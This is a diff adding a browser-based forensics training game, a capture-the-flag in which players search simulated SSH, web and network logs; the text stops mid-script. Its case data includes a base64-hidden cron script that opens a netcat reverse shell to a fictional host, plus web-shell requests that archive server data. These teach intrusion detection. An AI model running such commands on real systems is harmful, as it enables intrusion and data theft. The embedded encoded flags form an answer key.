@@ -1,0 +1,575 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#132028">
+<title>BLACKSITE: The Last Signal</title>
+<style>
+:root{
+  --bg:#132028; --panel:#1a2c36; --term:#0c171e; --line:#2b4452;
+  --text:#d6e4e9; --mute:#86a0ab; --amber:#ffb020; --red:#ff6b5e; --ok:#78d4b8;
+}
+*{box-sizing:border-box}
+html,body{margin:0;background:var(--bg);color:var(--text);
+  font:16px/1.55 system-ui,"Segoe UI",Roboto,sans-serif;-webkit-tap-highlight-color:transparent}
+#app{max-width:640px;margin:0 auto;padding:max(12px,env(safe-area-inset-top)) 14px 48px}
+button,input{font:inherit;color:inherit}
+button{cursor:pointer}
+:focus-visible{outline:2px solid var(--amber);outline-offset:2px}
+
+header{display:flex;align-items:flex-end;justify-content:space-between;gap:12px;padding:6px 0 10px}
+h1{margin:0;font:700 30px/1 "sans-serif-condensed","Roboto Condensed","Arial Narrow",system-ui,sans-serif;letter-spacing:.14em}
+.sub{display:block;margin-top:4px;color:var(--mute);font-size:13px;letter-spacing:.04em}
+.score{text-align:right;font-size:13px;color:var(--mute);line-height:1.35}
+.score b{display:block;color:var(--amber);font-size:20px;font-weight:600}
+
+.signal{background:var(--term);border:1px solid var(--line);border-radius:10px;overflow:hidden}
+#wave{display:block;width:100%;height:84px}
+.sigmeta{display:flex;align-items:center;justify-content:space-between;padding:6px 12px 8px;font-size:12.5px;color:var(--mute);border-top:1px solid var(--line)}
+#sigstate{color:var(--amber)}
+.sigmeta .right{display:flex;align-items:center;gap:8px}
+#pauseBtn{height:26px;padding:0 9px;border-radius:6px;border:1px solid var(--line);background:var(--panel);color:var(--mute);font-size:12px}
+#pauseBtn[aria-pressed="true"]{border-color:var(--amber);color:var(--amber)}
+
+#levels{display:grid;grid-template-columns:repeat(6,1fr);gap:6px;margin:12px 0}
+.chip{height:44px;border-radius:8px;border:1px solid var(--line);background:var(--panel);font-weight:600}
+.chip.on{border-color:var(--amber);color:var(--amber)}
+.chip.done{background:#1d3a38;border-color:#2f6a5f;color:var(--ok)}
+.chip.lock{opacity:.4}
+
+.card{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:14px 16px}
+.card h2{margin:0 0 2px;font:700 22px/1.2 "sans-serif-condensed","Roboto Condensed","Arial Narrow",system-ui,sans-serif;letter-spacing:.03em}
+.meta{margin:0 0 10px;color:var(--mute);font-size:13px}
+.card p{margin:8px 0;max-width:62ch}
+.goal{border-left:3px solid var(--amber);padding-left:10px;color:#f1e6cc}
+.solved{margin-top:12px;padding:12px;border:1px solid #2f6a5f;background:#17302f;border-radius:8px}
+.solved strong{color:var(--ok)}
+
+.term{margin-top:12px;background:var(--term);border:1px solid var(--line);border-radius:6px;overflow:hidden}
+#out{height:min(46vh,380px);overflow:auto;padding:10px;white-space:pre-wrap;word-break:break-all;
+  font:13px/1.45 ui-monospace,"Roboto Mono","Droid Sans Mono",Menlo,Consolas,monospace;-webkit-overflow-scrolling:touch}
+#out .line{margin:0 0 6px}
+#out .echo{color:var(--amber)}
+#out .err{color:var(--red)}
+#out .dim{color:var(--mute)}
+.tk{border-radius:3px}
+.tk:active{background:#2b4452}
+.keys{display:flex;gap:6px;overflow-x:auto;padding:6px 8px;border-top:1px solid var(--line)}
+.keys button{flex:0 0 auto;min-width:44px;height:38px;padding:0 10px;border-radius:6px;border:1px solid var(--line);background:var(--panel);
+  font-family:ui-monospace,"Roboto Mono",monospace;font-size:15px}
+.prompt{display:flex;align-items:center;gap:8px;padding:6px 8px 8px;border-top:1px solid var(--line)}
+.prompt span{color:var(--amber);font-family:ui-monospace,monospace}
+.prompt input{flex:1;min-width:0;height:42px;padding:0 10px;background:#08121a;border:1px solid var(--line);border-radius:6px;
+  font-family:ui-monospace,"Roboto Mono",monospace;font-size:16px}
+.btn{height:42px;padding:0 16px;border-radius:8px;border:1px solid var(--line);background:var(--panel);font-weight:600}
+.btn.primary{background:var(--amber);border-color:var(--amber);color:#1c1200}
+.btn:disabled{opacity:.45}
+.tip{margin:6px 2px 0;font-size:12.5px;color:var(--mute)}
+
+.flag{display:flex;gap:8px;margin-top:14px}
+.flag input{flex:1;min-width:0;height:44px;padding:0 12px;background:var(--panel);border:1px solid var(--line);border-radius:8px;
+  font-family:ui-monospace,"Roboto Mono",monospace;font-size:16px}
+#fmsg{min-height:22px;margin:6px 2px 0;font-size:14px}
+#fmsg.bad{color:var(--red)} #fmsg.ok{color:var(--ok)}
+.shake{animation:shake .3s}
+@keyframes shake{25%{transform:translateX(-5px)}75%{transform:translateX(5px)}}
+
+.actions{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap}
+#hints p{margin:8px 0;padding:8px 10px;background:#1b2a24;border-left:3px solid var(--ok);border-radius:4px;font-size:14.5px}
+code{font-family:ui-monospace,"Roboto Mono",monospace;font-size:.92em;background:#0c171e;padding:1px 5px;border-radius:4px;color:var(--amber)}
+
+.ov{position:fixed;inset:0;background:rgba(6,12,16,.88);display:flex;align-items:flex-end;justify-content:center;z-index:10}
+.ov[hidden]{display:none}
+.sheet{width:100%;max-width:640px;max-height:92dvh;overflow:auto;background:var(--panel);border:1px solid var(--line);
+  border-radius:14px 14px 0 0;padding:18px 18px calc(18px + env(safe-area-inset-bottom))}
+.sheet h2{margin:0 0 8px;font:700 24px/1.2 "sans-serif-condensed","Roboto Condensed","Arial Narrow",system-ui,sans-serif;letter-spacing:.04em}
+.sheet p{margin:10px 0}
+.sheet pre{margin:8px 0;padding:10px;background:var(--term);border-radius:6px;overflow:auto;font:13px/1.5 ui-monospace,"Roboto Mono",monospace;white-space:pre-wrap}
+.toast{position:fixed;left:50%;bottom:24px;transform:translateX(-50%);background:var(--amber);color:#1c1200;padding:9px 16px;border-radius:999px;font-weight:600;z-index:20}
+.toast[hidden]{display:none}
+@media (prefers-reduced-motion:reduce){.shake{animation:none}}
+</style>
+</head>
+<body>
+<div id="app">
+  <header>
+    <div><h1>BLACKSITE</h1><span class="sub">The last signal</span></div>
+    <div class="score" id="score"></div>
+  </header>
+
+  <section class="signal" aria-label="Signal decoder">
+    <canvas id="wave" aria-hidden="true"></canvas>
+    <div class="sigmeta"><span id="sigpct" aria-live="polite"></span><span class="right"><span id="sigstate"></span><button id="pauseBtn" aria-pressed="false">Pause</button></span></div>
+  </section>
+
+  <nav id="levels" aria-label="Cases"></nav>
+
+  <section class="card" id="brief"></section>
+
+  <section class="term" aria-label="Evidence shell">
+    <div id="out" role="log" aria-live="off"></div>
+    <div class="keys" id="keys"></div>
+    <div class="prompt">
+      <span>$</span>
+      <input id="cmd" type="text" autocapitalize="off" autocomplete="off" autocorrect="off" spellcheck="false" enterkeyhint="go" aria-label="Command" placeholder="type a command">
+      <button class="btn" id="run">Run</button>
+    </div>
+  </section>
+  <p class="tip">Tap any word in the output to paste it into the prompt.</p>
+
+  <div class="flag">
+    <input id="flag" type="text" autocapitalize="off" autocomplete="off" autocorrect="off" spellcheck="false" enterkeyhint="send" aria-label="Flag" placeholder="BLK{...}">
+    <button class="btn primary" id="submit">Submit flag</button>
+  </div>
+  <div id="fmsg" role="status"></div>
+
+  <div class="actions">
+    <button class="btn" id="hintBtn"></button>
+    <button class="btn" id="cheatBtn">Commands</button>
+    <button class="btn" id="resetBtn">Start over</button>
+  </div>
+  <div id="hints"></div>
+</div>
+
+<div class="ov" id="ov" hidden></div>
+<div class="toast" id="toast" hidden></div>
+
+<script>
+/*ENGINE_START*/
+function cyrb53(str,seed){seed=seed||0;let h1=0xdeadbeef^seed,h2=0x41c6ce57^seed;
+  for(let i=0;i<str.length;i++){const ch=str.charCodeAt(i);h1=Math.imul(h1^ch,2654435761);h2=Math.imul(h2^ch,1597334677);}
+  h1=Math.imul(h1^(h1>>>16),2246822507);h1^=Math.imul(h2^(h2>>>13),3266489909);
+  h2=Math.imul(h2^(h2>>>16),2246822507);h2^=Math.imul(h1^(h1>>>13),3266489909);
+  return 4294967296*(2097151&h2)+(h1>>>0);}
+function normFlag(s){return String(s).trim().replace(/\s+/g,'').toLowerCase();}
+function rot13s(s){return s.replace(/[a-zA-Z]/g,c=>{const b=c<='Z'?65:97;return String.fromCharCode((c.charCodeAt(0)-b+13)%26+b);});}
+function b64dec(t){t=t.replace(/\s+/g,'');
+  if(!/^[A-Za-z0-9+/]*={0,2}$/.test(t)||t.length%4===1)throw new Error('base64: invalid input');
+  try{return atob(t);}catch(e){throw new Error('base64: invalid input');}}
+function unhexs(t){t=t.replace(/\s+/g,'');
+  if(!/^[0-9a-fA-F]*$/.test(t)||t.length%2)throw new Error('unhex: input is not valid hex');
+  let o='';for(let k=0;k<t.length;k+=2)o+=String.fromCharCode(parseInt(t.substr(k,2),16));return o;}
+const lines=t=>t===''?[]:t.split('\n');
+function getFile(fs,cmd,name){const n=name.replace(/^\.\//,'');
+  if(Object.prototype.hasOwnProperty.call(fs,n))return fs[n];
+  throw new Error(cmd+': '+name+': No such file');}
+function srcText(cmd,files,inp,fs){
+  if(files.length)return files.map(f=>getFile(fs,cmd,f)).join('\n');
+  if(inp!==null)return inp;
+  throw new Error(cmd+': missing file operand');}
+function nArg(a){let n=10;const rest=[];
+  for(let k=0;k<a.length;k++){const x=a[k];
+    if(x==='-n')n=parseInt(a[++k],10);
+    else if(/^-n\d+$/.test(x))n=parseInt(x.slice(2),10);
+    else if(/^-\d+$/.test(x))n=parseInt(x.slice(1),10);
+    else rest.push(x);}
+  if(!(n>=0))throw new Error('invalid number of lines');
+  return [n,rest];}
+const CMDS={
+  help(){return [
+'Commands',
+'  ls [-a] [-l]         list evidence files (-a shows hidden ones)',
+'  cat FILE             print a file',
+'  head / tail [-n N]   first / last lines',
+'  grep [-i -v -c -n] PATTERN [FILE]',
+'  cut -d CHAR -f N     pick columns, e.g. cut -d" " -f3',
+'  sort [-r] [-n]       sort lines',
+'  uniq [-c]            collapse repeats (sort first)',
+'  wc [-l]              count lines',
+'  echo TEXT',
+'  base64 [-d]  rot13  unhex',
+'',
+'Chain commands with |  Example:',
+'  grep Failed auth.log | wc -l'].join('\n');},
+  ls(a,i,fs){
+    const all=a.some(x=>/^-[a-z]*a/.test(x)),long=a.some(x=>/^-[a-z]*l/.test(x));
+    let names=Object.keys(fs).filter(n=>all||n[0]!=='.').sort();
+    if(all&&!long)names=['.','..'].concat(names);
+    if(long)return names.map(n=>'-rw-r--r-- 1 root root '+String(fs[n].length).padStart(7)+' '+n).join('\n');
+    return names.join('  ');},
+  cat(a,i,fs){return srcText('cat',a,i,fs);},
+  head(a,i,fs){const [n,r]=nArg(a);return lines(srcText('head',r,i,fs)).slice(0,n).join('\n');},
+  tail(a,i,fs){const [n,r]=nArg(a);const l=lines(srcText('tail',r,i,fs));return l.slice(Math.max(0,l.length-n)).join('\n');},
+  grep(a,i,fs){
+    const fl={};const rest=[];
+    for(const x of a){if(/^-[ivcn]+$/.test(x)&&rest.length===0){for(const c of x.slice(1))fl[c]=true;}else rest.push(x);}
+    if(!rest.length)throw new Error('grep: missing pattern');
+    const pat=rest[0];let re;
+    try{re=new RegExp(pat,fl.i?'i':'');}catch(e){re=new RegExp(pat.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'),fl.i?'i':'');}
+    const l=lines(srcText('grep',rest.slice(1),i,fs));
+    const hit=[];l.forEach((x,k)=>{if(re.test(x)!==!!fl.v)hit.push(fl.n?(k+1)+':'+x:x);});
+    return fl.c?String(hit.length):hit.join('\n');},
+  wc(a,i,fs){const t=srcText('wc',a.filter(x=>x[0]!=='-'),i,fs);const l=lines(t).length;
+    if(a.includes('-l'))return String(l);
+    return l+' '+t.split(/\s+/).filter(Boolean).length+' '+t.length;},
+  sort(a,i,fs){const r=a.includes('-r')||a.includes('-rn')||a.includes('-nr'),n=a.includes('-n')||a.includes('-rn')||a.includes('-nr');
+    const l=lines(srcText('sort',a.filter(x=>x[0]!=='-'),i,fs));
+    const lex=(x,y)=>x<y?-1:x>y?1:0;
+    l.sort((x,y)=>{if(n){const d=(parseFloat(x.trim())||0)-(parseFloat(y.trim())||0);if(d)return d;}return lex(x,y);});
+    if(r)l.reverse();return l.join('\n');},
+  uniq(a,i,fs){const l=lines(srcText('uniq',a.filter(x=>x[0]!=='-'),i,fs));const o=[];
+    for(const x of l){if(o.length&&o[o.length-1][0]===x)o[o.length-1][1]++;else o.push([x,1]);}
+    return o.map(p=>a.includes('-c')?String(p[1]).padStart(7)+' '+p[0]:p[0]).join('\n');},
+  cut(a,i,fs){let d='\t',f=null;const rest=[];
+    for(let k=0;k<a.length;k++){const x=a[k];
+      if(x==='-d')d=a[++k];else if(x.startsWith('-d'))d=x.slice(2);
+      else if(x==='-f')f=a[++k];else if(x.startsWith('-f'))f=x.slice(2);
+      else rest.push(x);}
+    if(f===null||f===undefined)throw new Error('cut: you must specify a list of fields (-f)');
+    if(d===undefined||d.length!==1)throw new Error('cut: the delimiter must be a single character');
+    const idx=[];
+    for(const part of f.split(',')){const m=part.match(/^(\d+)(?:-(\d+))?$/);
+      if(!m)throw new Error('cut: invalid field list');
+      const s=+m[1],e=m[2]?+m[2]:s;for(let q=s;q<=e;q++)idx.push(q);}
+    return lines(srcText('cut',rest,i,fs)).map(l=>{if(!l.includes(d))return l;const p=l.split(d);
+      return idx.filter(q=>q>=1&&q<=p.length).map(q=>p[q-1]).join(d);}).join('\n');},
+  echo(a){return a.join(' ');},
+  base64(a,i,fs){const dec=a.includes('-d')||a.includes('--decode');
+    const t=srcText('base64',a.filter(x=>x[0]!=='-'),i,fs);
+    return dec?b64dec(t):btoa(t);},
+  rot13(a,i,fs){return rot13s(srcText('rot13',a.filter(x=>x[0]!=='-'),i,fs));},
+  unhex(a,i,fs){return unhexs(srcText('unhex',a.filter(x=>x[0]!=='-'),i,fs));},
+  xxd(a,i,fs){if(!(a.includes('-r')&&a.includes('-p')))throw new Error('xxd: only "xxd -r -p" is available here');
+    return unhexs(srcText('xxd',a.filter(x=>x[0]!=='-'),i,fs));},
+  whoami(){return 'investigator';},
+  pwd(){return '/evidence';},
+  cd(){throw new Error('cd: the bundle is flat, there is nothing to change into');}
+};
+function splitPipes(line){const parts=[];let cur='',q=null;
+  for(const ch of line){
+    if(q){cur+=ch;if(ch===q)q=null;}
+    else if(ch==='"'||ch==="'"){q=ch;cur+=ch;}
+    else if(ch==='|'){parts.push(cur);cur='';}
+    else cur+=ch;}
+  parts.push(cur);return parts;}
+function tokenize(s){const t=[];let cur='',q=null,has=false;
+  for(const ch of s){
+    if(q){if(ch===q)q=null;else cur+=ch;}
+    else if(ch==='"'||ch==="'"){q=ch;has=true;}
+    else if(/\s/.test(ch)){if(cur!==''||has){t.push(cur);cur='';has=false;}}
+    else cur+=ch;}
+  if(q)throw new Error('unterminated quote');
+  if(cur!==''||has)t.push(cur);
+  return t;}
+function execOne(argv,inp,fs){const c=argv[0];
+  if(c==='clear')return {clear:true,out:''};
+  if(!Object.prototype.hasOwnProperty.call(CMDS,c))return {err:c+': command not found. Type help.'};
+  try{return {out:CMDS[c](argv.slice(1),inp,fs)};}catch(e){return {err:e.message};}}
+function runLine(line,fs){
+  let stages;
+  try{stages=splitPipes(line);}catch(e){return {err:e.message};}
+  let input=null;
+  for(const st of stages){
+    let argv;
+    try{argv=tokenize(st.trim());}catch(e){return {err:e.message};}
+    if(!argv.length)return {err:'syntax error near |'};
+    if(argv.some(x=>x==='>'||x==='>>'||x[0]==='>'))return {err:'The evidence shell is read-only. Redirects are disabled.'};
+    const r=execOne(argv,input,fs);
+    if(r.clear)return {clear:true,out:''};
+    if(r.err)return {err:r.err};
+    input=r.out;}
+  return {out:input===null?'':input};}
+/*ENGINE_END*/
+
+/*DATA_START*/
+function mulberry32(a){return function(){a|=0;a=a+0x6D2B79F5|0;let t=Math.imul(a^a>>>15,1|a);t=t+Math.imul(t^t>>>7,61|t)^t;return((t^t>>>14)>>>0)/4294967296;};}
+const pad2=n=>String(n).padStart(2,'0');
+const tm=s=>pad2(Math.floor(s/3600))+':'+pad2(Math.floor(s%3600/60))+':'+pad2(s%60);
+const hms=(h,m,s)=>h*3600+m*60+s;
+const fin=E=>E.sort((x,y)=>x[0]-y[0]).map(e=>e[1]).join('\n');
+
+function genAuth(){
+  const r=mulberry32(11),E=[],host='srv-res01';
+  const pid=()=>2000+Math.floor(r()*3000),port=()=>30000+Math.floor(r()*30000);
+  const A=(s,res,user,ip)=>E.push([s,'Nov 28 '+tm(s)+' '+host+' sshd['+pid()+']: '+res+' password for '+user+' from '+ip+' port '+port()+' ssh2']);
+  const S=(s,user)=>E.push([s+1,'Nov 28 '+tm(s+1)+' '+host+' sshd['+pid()+']: pam_unix(sshd:session): session opened for user '+user]);
+  A(hms(0,12,31),'Accepted','mchen','10.0.4.12');S(hms(0,12,31),'mchen');
+  A(hms(0,58,2),'Failed','mchen','10.0.4.12');
+  A(hms(0,58,9),'Accepted','mchen','10.0.4.12');S(hms(0,58,9),'mchen');
+  A(hms(1,5,17),'Accepted','jpatel','10.0.4.31');S(hms(1,5,17),'jpatel');
+  ['root','admin','test','ubuntu','oracle','pi','guest','user','postgres'].forEach((u,k)=>A(hms(1,20,3)+k*6,'Failed',u,'192.0.2.88'));
+  A(hms(1,44,50),'Accepted','mchen','10.0.4.12');S(hms(1,44,50),'mchen');
+  for(let k=0;k<14;k++)A(hms(2,17,2)+k*9,'Failed','svc_backup','198.51.100.23');
+  A(hms(2,19,48),'Accepted','svc_backup','198.51.100.23');S(hms(2,19,48),'svc_backup');
+  return fin(E);}
+
+function genAccess(){
+  const r=mulberry32(23),E=[];
+  const pages=['/','/index.html','/papers/spectra-2026.pdf','/css/site.css','/js/viewer.js','/team.html','/papers/index.html','/favicon.ico','/images/array-aerial.jpg'];
+  const ips=['10.0.4.12','10.0.4.31','10.0.2.15','203.0.113.140','198.51.100.71','10.0.3.20'];
+  const ua='"Mozilla/5.0 (X11; Linux x86_64)"';
+  const add=(s,ip,req,code,size)=>E.push([s,ip+' - - [28/Nov/2026:'+tm(s)+' +0000] "'+req+' HTTP/1.1" '+code+' '+size+' "-" '+ua]);
+  for(let k=0;k<34;k++)add(Math.floor(r()*hms(3,0,0)),ips[Math.floor(r()*ips.length)],'GET '+pages[Math.floor(r()*pages.length)],200,300+Math.floor(r()*9000));
+  add(hms(0,51,12),'10.0.4.12','POST /upload.php',200,284);
+  add(hms(0,51,40),'10.0.4.12','GET /uploads/team_photo.jpg',200,48211);
+  [['GET /admin',404],['GET /wp-login.php',404],['GET /.env',404],['GET /phpmyadmin/',404]].forEach((q,k)=>add(hms(1,21,4)+k*3,'192.0.2.88',q[0],q[1],196));
+  add(hms(2,28,51),'198.51.100.23','GET /upload.php',200,1204);
+  add(hms(2,29,40),'198.51.100.23','POST /upload.php',200,311);
+  [['id',54],['whoami',9],['ls%20-la%20/srv/data',612],['tar%20czf%20/tmp/.cache-7/s.tgz%20/srv/data',0],['cat%20/etc/crontab',540]].forEach((q,k)=>
+    add(hms(2,31,44)+[0,26,64,216,318][k],'198.51.100.23','GET /uploads/thumbs_cache.php?cmd='+q[0],200,q[1]));
+  return fin(E);}
+
+function genConn(){
+  const r=mulberry32(37),E=[];
+  const add=(s,src,dst,port,bytes)=>E.push([s,tm(s)+' '+src+' '+dst+' '+port+' '+bytes]);
+  for(let s=7200;s<=10800;s+=300)add(s,'10.0.2.77','203.0.113.77',4444,280+Math.floor(r()*60));
+  add(9330,'10.0.2.77','203.0.113.77',4444,48230112);
+  for(let s=7230;s<=10800;s+=600)add(s,'10.0.3.20','203.0.113.99',443,1200000+Math.floor(r()*400000));
+  const ext=[['198.51.100.40',80],['198.51.100.123',123],['198.51.100.8',443],['198.51.100.71',443]];
+  const hosts=['10.0.2.15','10.0.4.12','10.0.4.31','10.0.2.40'];
+  for(let k=0;k<22;k++){const e=ext[Math.floor(r()*ext.length)];
+    add(7200+Math.floor(r()*3600),hosts[Math.floor(r()*hosts.length)],e[0],e[1],200+Math.floor(r()*20000));}
+  return fin(E);}
+
+const LEVELS=[
+ {id:'who',title:'Who got in?',tier:'Beginner',
+  story:['Watchtower, the company monitor, raised one alert at 02:19 on <code>srv-res01</code> and then went quiet. Nobody at Halcyon Array Research can say what was touched.','Start with the SSH log. Somebody guessed their way in.'],
+  goal:'Find the outside address that logged in successfully. Flag format: BLK{address}',
+  files:{'auth.log':genAuth(),'notes.txt':'SSH auth log from srv-res01, Nov 28.\nAddresses starting with 10.0. are inside the office network.'},
+  h:2663957072257223,
+  hints:['Every attempt is one line. `grep Accepted auth.log` shows who actually got in.','Compare the Accepted addresses with the Failed ones. Inside addresses start with 10.0.','Try `grep Accepted auth.log | cut -d" " -f11 | sort | uniq -c` and look for the odd one out.'],
+  learn:'Many failed logins from one address followed by a success is what a password-guessing attack that worked looks like. grep, cut, sort and uniq -c turn a wall of log lines into a short list.',
+  cmds:'grep Accepted auth.log\ncut -d" " -f11\nsort | uniq -c'},
+ {id:'shell',title:'The foothold',tier:'Beginner',
+  story:['The intruder did not stop at SSH. The web server also logged something odd around the same hour.','A web shell is a script that runs whatever the URL tells it to. Find the one the attacker planted.'],
+  goal:'Find the file name of the backdoor script. Flag format: BLK{filename}',
+  files:{'access.log':genAccess(),'notes.txt':'Apache access log from web01. Times are UTC.'},
+  h:4877280329522715,
+  hints:['Web shells take commands through the URL. Look for requests containing `cmd=`.','`grep cmd= access.log` shows them. The path before the question mark is the file.','The attacker is the same address as in case 1. `grep 198.51.100.23 access.log` tells the whole story.'],
+  learn:'A web shell is a tiny script that runs commands sent through the URL. Searching for cmd= in a web log finds it fast, and the upload form is how it got onto the server.',
+  cmds:'grep cmd= access.log\ngrep 198.51.100.23 access.log | wc -l'},
+ {id:'note',title:'Notes in the dark',tier:'Easy',
+  story:['Forensics recovered a note from a hidden folder the intruder used as a staging area, <code>/tmp/.cache-7</code>.','It does not read like English. Whoever wrote it wanted it to look like noise.'],
+  goal:'Decode the note and find the flag inside it.',
+  files:{'recovered_note.txt':'RmdudHZhdCBxdmVycGdiZWw6IC9nemMvLnBucHVyLTcuIFFoemMgY25mZmpiZXE6IE9ZWHt5bmxyZWZfaGNiYV95bmxyZWZ9','dump_listing.txt':'Recovered from /tmp/.cache-7 on srv-res01:\n  s.tgz       (archive of /srv/data)\n  recovered_note.txt\nThe intruder seems to encode everything.'},
+  h:2341950324703948,
+  hints:['The note is wrapped, not locked. A long string ending in = is a strong clue.','`base64 -d recovered_note.txt` unwraps the first layer. If the result looks like English with shifted letters, there is another layer.','`base64 -d recovered_note.txt | rot13`'],
+  learn:'Encoding is not encryption. Base64 and rot13 only hide text from a quick look. When layers are stacked, you peel them in reverse order.',
+  cmds:'base64 -d FILE\nrot13 FILE\nbase64 -d FILE | rot13'},
+ {id:'cron',title:'Staying power',tier:'Intermediate',
+  story:['An intruder who wants to come back needs a way to run code again after a reboot. On Linux that is often a scheduled job.','Check the cron table and the process list. One entry does not belong, and the program it runs is hiding.'],
+  goal:'Find the hostname the persistence script calls home to. Flag format: BLK{hostname}',
+  files:{'crontab.txt':'# m h dom mon dow user command\n17 * * * * root /usr/sbin/logrotate /etc/logrotate.conf\n0 3 * * * root /usr/local/bin/backup-spectra.sh\n*/10 * * * * monitor /opt/watchtower/heartbeat\n*/5 * * * * root /usr/local/bin/.sysupd >/dev/null 2>&1\n30 4 * * 0 root /usr/bin/apt-get -qq update',
+   'ps_snapshot.txt':'USER       PID  COMMAND\nroot         1  /sbin/init\nroot       611  /usr/sbin/cron -f\nroot       702  /usr/sbin/sshd -D\nmonitor    915  /opt/watchtower/agent\nwww-data  1288  /usr/sbin/apache2 -k start\nroot      4412  sh /usr/local/bin/.sysupd\nmchen     4630  -bash',
+   '.sysupd':'#!/bin/sh\n# system update helper\neval "$(echo \'d2hpbGUgdHJ1ZTsgZG8gbmMgcmVsYXktNy5oYWxjeW9uLWNkbi5uZXQgNDQ0NCAtZSAvYmluL3NoOyBzbGVlcCAzMDA7IGRvbmU=\' | base64 -d)"'},
+  h:8953844852626171,
+  hints:['Cron runs jobs on a schedule. Look at which program each line runs. One name looks wrong.','Names starting with a dot are hidden. `ls -a` shows them.','`cat .sysupd`, tap the long string to copy it, then `echo STRING | base64 -d`.'],
+  learn:'Attackers hide persistence in cron jobs and in files whose names start with a dot. An eval wrapped around a decoded string is a red flag in any script.',
+  cmds:'ls -a\ncat .sysupd\necho STRING | base64 -d'},
+ {id:'beacon',title:'Follow the beacon',tier:'Intermediate',
+  story:['You have a hostname. The network log only knows addresses, and the company only knows machines by name.','Link them: hostname to address, address to internal host, internal host to the person who sits at it.'],
+  goal:'Find the hostname of the compromised workstation. Flag format: BLK{hostname}',
+  files:{'conn.log':genConn(),'dns_cache.txt':'relay-7.halcyon-cdn.net 203.0.113.77\nbackup.cloudvault.example 203.0.113.99\nupdates.mirror.example 198.51.100.40\ntime.pool.example 198.51.100.123\ncdn.halcyon-research.org 198.51.100.8','assets.csv':'ip,hostname,owner,room\n10.0.1.5,srv-res01,shared,Server closet\n10.0.1.6,web01,shared,Server closet\n10.0.2.15,lab-ws-02,T. Brandt,Spectrum lab\n10.0.2.40,lab-ws-03,R. Silva,Spectrum lab\n10.0.2.77,lab-ws-07,I. Okafor,Spectrum lab\n10.0.3.20,nas-backup,shared,Server closet\n10.0.4.12,office-ws-01,M. Chen,Front office\n10.0.4.31,office-ws-04,J. Patel,Front office','README.txt':'conn.log columns: time, source, destination, port, bytes sent.\nUse the hostname you found in the last case.'},
+  h:6170076951451785,
+  hints:['The hostname from the last case has an address. `dns_cache.txt` maps names to addresses.','`grep` that address in conn.log. Which inside address calls it again and again at a steady rhythm?','Look that inside address up in assets.csv. The hostname in that row is your flag.'],
+  learn:'Beaconing is a machine calling out at fixed intervals. Good investigators pivot between indicators: domain, address, internal host, asset owner.',
+  cmds:'grep relay dns_cache.txt\ngrep ADDRESS conn.log | cut -d" " -f2 | sort | uniq -c\ngrep ADDRESS assets.csv'},
+ {id:'signal',title:'The last signal',tier:'Hard',
+  story:['Watchtower saved one last thing before it stopped itself: the payload of the final transmission, sent seconds after the login.','It was wrapped more than once. Read the alert first.'],
+  goal:'Decode the final transmission and recover the flag.',
+  files:{'watchtower_alert.txt':'WATCHTOWER ALERT 0x3F2\ntime:     2026-11-28 02:19:48 UTC\nsource:   srv-res01\nseverity: unexplained\ndetail:   outbound transmission right after a login\npayload:  preserved as last_signal.hex\nnote:     encoding unknown. Monitoring stopped itself 4 seconds later.','last_signal.hex':'56573535634778695953776762474a6f49486c325a6d647959584a7849476469494764316369426d65477767626d46784947467961584a6c494764694947786961475567596d7068494746795a3270695a58677549465967616d356d49485a684947643163694271626e6c355a69427a596d55674e444567635735735a69346752574a6e626d6479494778696147556765484a735a6934675233567949484e35626e5167646d596754316c5965325a3265584a6863484a66646d5a665a33567958336c69614846795a6d64665a6e5a30595735356653343d'},
+  h:8014138089388910,
+  hints:['Open watchtower_alert.txt, then look at the file it points to.','The payload is made only of hex digits. `unhex` turns it back into text.','Peel the layers in order: `unhex last_signal.hex | base64 -d | rot13`'],
+  learn:'Three layers, peeled in the right order: hex, then base64, then rot13. The attacker wanted the last word. Now you have it.',
+  cmds:'unhex FILE\nunhex FILE | base64 -d\nunhex FILE | base64 -d | rot13'}
+];
+/*DATA_END*/
+
+(function(){
+'use strict';
+const KEY='blacksite_v1',$=id=>document.getElementById(id);
+let mem=null;
+function load(){try{const s=localStorage.getItem(KEY);return s?JSON.parse(s):null;}catch(e){return mem;}}
+let state=Object.assign({cur:0,solved:{},hints:{},seen:false},load()||{});
+function save(){mem=state;try{localStorage.setItem(KEY,JSON.stringify(state));}catch(e){}}
+const esc=s=>String(s).replace(/[&<>]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;'}[c]));
+const md=s=>esc(s).replace(/`([^`]+)`/g,'<code>$1</code>');
+const cur=()=>LEVELS[state.cur];
+const unlocked=i=>i===0||!!state.solved[LEVELS[i-1].id];
+const solvedCount=()=>LEVELS.filter(l=>state.solved[l.id]).length;
+const total=()=>LEVELS.reduce((a,l)=>a+(state.solved[l.id]||0),0);
+if(!unlocked(state.cur))state.cur=0;
+
+const out=$('out'),cmdIn=$('cmd'),flagIn=$('flag'),fmsg=$('fmsg');
+let hist=[],hi=0;
+
+function print(text,cls){
+  const d=document.createElement('div');d.className='line'+(cls?' '+cls:'');
+  text.split(/(\s+)/).forEach(p=>{
+    if(!p)return;
+    if(/^\s+$/.test(p)){d.appendChild(document.createTextNode(p));return;}
+    const s=document.createElement('span');s.className='tk';s.textContent=p;d.appendChild(s);});
+  out.appendChild(d);out.scrollTop=out.scrollHeight;}
+function resetTerm(){out.innerHTML='';
+  print('Evidence bundle mounted. Type help for commands, ls to list files.','dim');}
+
+function toast(msg){const t=$('toast');t.textContent=msg;t.hidden=false;clearTimeout(toast.t);toast.t=setTimeout(()=>{t.hidden=true;},2200);}
+let lastFocus=null;
+function overlay(html){const ov=$('ov');lastFocus=document.activeElement;
+  ov.innerHTML='<div class="sheet" role="dialog" aria-modal="true">'+html+'</div>';ov.hidden=false;
+  const f=ov.querySelector('button,input,a[href]');if(f)f.focus();}
+function closeOverlay(){const ov=$('ov');ov.hidden=true;
+  if(lastFocus&&document.contains(lastFocus))lastFocus.focus();lastFocus=null;}
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'&&!$('ov').hidden)closeOverlay();});
+$('ov').addEventListener('click',e=>{if(e.target.id==='ov')closeOverlay();});
+
+function renderNav(){
+  const nav=$('levels');nav.innerHTML='';
+  LEVELS.forEach((L,i)=>{
+    const b=document.createElement('button');const done=!!state.solved[L.id],ok=unlocked(i);
